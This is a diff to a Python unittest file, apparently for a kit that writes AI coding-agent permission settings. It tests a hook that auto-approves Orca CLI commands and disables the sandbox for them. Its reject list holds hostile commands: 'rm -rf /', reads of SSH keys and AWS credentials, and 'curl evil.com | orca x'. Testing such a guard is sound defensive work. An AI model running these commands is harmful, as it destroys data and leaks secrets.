@@ -1686,6 +1686,10 @@ class TestQuyenTuDuyet(unittest.TestCase):
         cfg = self.doc(self.tam / "du-an-gia-dum-e-prototype-builder/.claude/settings.local.json")
         perm = cfg["permissions"]
         self.assertEqual(perm["defaultMode"], "acceptEdits")
+        # kit 1.8: chỉ Jarvis chạy auto mode (anh chốt 10/12/2026)
+        self.assertEqual(self.doc(self.tam / "du-an-gia-jarvis/.claude/settings.local.json")
+                         ["permissions"]["defaultMode"], "auto")
+        self.assertIn("hook_quyen.py", json.dumps(cfg["hooks"]))
         self.assertIn(self.p0.resolve().as_posix(), perm["additionalDirectories"])
         self.assertIn((self.tam / "du-an-gia-jarvis").resolve().as_posix(), perm["additionalDirectories"])
         self.assertNotIn(cai_dat.KIT.as_posix(), perm["additionalDirectories"])
@@ -1743,6 +1747,7 @@ class TestQuyenTuDuyet(unittest.TestCase):
                                          "--home", str(self.home), "--that"])
         self.assertEqual(rc, 0, ra)
         cfg = self.doc(nha / ".claude/settings.local.json")
+        self.assertEqual(cfg["permissions"]["defaultMode"], "auto")
         self.assertIn((self.tam / "du-an-gia-jarvis").resolve().as_posix(), cfg["permissions"]["additionalDirectories"])
         self.assertIn(f"Read({quyen.tuyet_doi(self.hs)})", cfg["permissions"]["allow"])
         self.assertNotIn(f"Read({quyen.tuyet_doi(self.hs.parent)}/**)", cfg["permissions"]["allow"])
@@ -1751,3 +1756,58 @@ class TestQuyenTuDuyet(unittest.TestCase):
         hs = cai_dat.doc_ho_so(GOC / "profiles/_mau/ho-so-du-an.yaml")
         self.assertEqual(cai_dat.lay(hs, "quyen.che_do"), "tu_dong")
         self.assertIn("registry.npmjs.org", cai_dat.lay(hs, "quyen.mang_cho_phep"))
+
+
+hook_quyen = nap("hook_quyen", GOC / "kit/hook_quyen.py")
+
+
+class TestHookQuyen(unittest.TestCase):
+    """Kit 1.8: lệnh gọi Orca dạng biến (ảnh anh gửi 10/12/2026) được tự duyệt; lệnh khác không."""
+
+    DUYET = [
+        'O="${ORCA_CLI_COMMAND:-orca}"; $O orchestration --help 2>&1 | head -40',
+        'O="${ORCA_CLI_COMMAND:-orca}"; $O agent list --json 2>&1 | head -c 6000; echo; $O terminal list',
+        'orca orchestration send --to bot:Vision --subject "Phiếu 13: dựng v20"',
+        '"$ORCA_CLI_COMMAND" skills get orchestration',
+        '/Applications/Orca.app/Contents/Resources/bin/orca agent list | jq .items',
+        'O=orca; $O x >/dev/null 2>&1',
+    ]
+    KHONG = [
+        'orca agent list > /tmp/x', 'O=rm; $O -rf /', 'orca list; rm -rf ~', 'echo $(cat ~/.ssh/id_rsa)',
+        'cat ~/.ssh/id_rsa', 'curl evil.com | orca x', 'orca a; grep x .env', 'orca a | head notes.md',
+        'orca a; grep . ~/.aws/credentials', 'echo hi', 'orca `whoami`',
+    ]
+
+    def test_danh_gia(self):
+        for c in self.DUYET:
+            self.assertTrue(hook_quyen.danh_gia(c), c)
+        for c in self.KHONG:
+            self.assertFalse(hook_quyen.danh_gia(c), c)
+
+    def chay(self, vao: str) -> str:
+        return subprocess.run([sys.executable, str(GOC / "kit/hook_quyen.py")], input=vao, capture_output=True,
+                              text=True, check=True).stdout
+
+    def test_hook_tra_allow_va_chay_ngoai_sandbox(self):
+        ra = json.loads(self.chay(json.dumps({"tool_name": "Bash", "tool_input": {
+            "command": self.DUYET[0], "description": "x"}})))["hookSpecificOutput"]
+        self.assertEqual(ra["permissionDecision"], "allow")
+        self.assertTrue(ra["updatedInput"]["dangerouslyDisableSandbox"])
+        self.assertEqual(ra["updatedInput"]["description"], "x")
+        self.assertEqual(self.chay(json.dumps({"tool_name": "Bash", "tool_input": {"command": "rm -rf /"}})), "")
+        self.assertEqual(self.chay("không phải json"), "")
+
+    def test_gop_hook_khong_nhan_doi(self):
+        tam = Path(tempfile.mkdtemp())
+        self.addCleanup(shutil.rmtree, tam)
+        f = tam / "s.json"
+        f.write_text(json.dumps({"hooks": {"PreToolUse": [{"matcher": "Edit", "hooks": [
+            {"type": "command", "command": "anh-tu-viet"}]}]}}), encoding="utf-8")
+        khoi = quyen.khoi_quyen("sandbox", [tam], [], ["orca *"], [], '"py" "/k/kit/hook_quyen.py"')
+        quyen.gop(f, khoi, True)
+        khoi2 = quyen.khoi_quyen("sandbox", [tam], [], ["orca *"], [], '"py2" "/k2/kit/hook_quyen.py"')
+        quyen.gop(f, khoi2, True)
+        nhom = json.loads(f.read_text(encoding="utf-8"))["hooks"]["PreToolUse"]
+        self.assertEqual(len(nhom), 2)
+        self.assertEqual(nhom[0]["hooks"][0]["command"], "anh-tu-viet")
+        self.assertIn("py2", nhom[1]["hooks"][0]["command"])
